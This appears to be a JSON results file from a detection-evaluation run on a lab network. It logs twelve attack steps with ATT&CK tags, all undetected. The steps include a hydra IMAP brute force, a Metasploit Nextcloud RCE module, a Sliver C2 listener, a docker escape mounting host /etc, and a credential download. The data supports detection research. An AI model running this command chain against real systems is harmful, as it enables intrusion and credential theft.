@@ -1,0 +1,130 @@
+{
+ "scenario": "scenario_7",
+ "victim": "inetfw",
+ "n_events": 5,
+ "files": [
+  {
+   "file": "/tmp/s8/data/scenario_7/scenario_7/inetfw/logs/log/auth.log",
+   "kind": "auth",
+   "events": 5
+  }
+ ],
+ "steps": [
+  {
+   "ts": "2026-01-21T10:10:08+00:00",
+   "kind": "Shell-Command",
+   "cmd": "dnsenum -f /usr/local/share/SecLists/Discovery/DNS/subdomains-top1million-5000.txt --dnsserver 192.42.0.233 attackbed.co",
+   "tech": "T1590.002,T1591",
+   "tactic": "Reconnaissance",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:10:27+00:00",
+   "kind": "Shell-Command",
+   "cmd": "./smtp-user-enum.pl  -M VRFY -U smtp-user.txt -t mail.attackbed.com",
+   "tech": "T1589.002",
+   "tactic": "Reconnaissance",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:11:12+00:00",
+   "kind": "Shell-Command",
+   "cmd": "hydra -l \"alice@attackbed.com\" -P smtp-pass.txt -c 5 -s 143 mail.attackbed.com imap",
+   "tech": "T1078.002,T1110.001,T1133",
+   "tactic": "Initial Access",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:32:35+00:00",
+   "kind": "Sliver-command",
+   "cmd": "start_https_listener",
+   "tech": "T1071.001,T1573.001",
+   "tactic": "Command and Control",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:33:10+00:00",
+   "kind": "Msf-Module",
+   "cmd": "exploit/unix/webapp/nextcloud_workflows_rce",
+   "tech": "T1190,T1059.004,T1095",
+   "tactic": "Initial Access, Execution,Command and Control",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:34:46+00:00",
+   "kind": "Msf-Session-Command",
+   "cmd": "getuid",
+   "tech": "T1033",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:35:49+00:00",
+   "kind": "Shell-Command",
+   "cmd": "docker -H tcp://localhost:1090 ps",
+   "tech": "T1057",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:36:34+00:00",
+   "kind": "Shell-Command",
+   "cmd": "docker -H tcp://localhost:1090 network list",
+   "tech": "T1016 ",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:37:19+00:00",
+   "kind": "Shell-Command",
+   "cmd": "docker -H tcp://localhost:1090 run --rm -t -u root --network=nextcloud_default -v /etc:/root/etc  kalilinux/kali-rolling",
+   "tech": "T1610,T1525,T1053.003,T1210",
+   "tactic": "Defense Evasion,Execution,Persistence,Privilege Escalation,Lateral Movement",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:44:09+00:00",
+   "kind": "Sliver-Session-command",
+   "cmd": "ls",
+   "tech": "T1083",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:44:55+00:00",
+   "kind": "Sliver-Session-command",
+   "cmd": "ps",
+   "tech": "T1057",
+   "tactic": "Discovery",
+   "rules": [],
+   "visible": false
+  },
+  {
+   "ts": "2026-01-21T10:45:55+00:00",
+   "kind": "Sliver-Session-command",
+   "cmd": "download",
+   "tech": "T1003.008,T1041",
+   "tactic": "Credential Access,Collection,Exfiltration",
+   "rules": [],
+   "visible": false
+  }
+ ],
+ "flag_before_attack": 0,
+ "flag_before_attack_rules": [],
+ "summary": {
+  "steps": 12,
+  "detected": 0,
+  "visible": 0,
+  "visible_detected": 0
+ }
+}
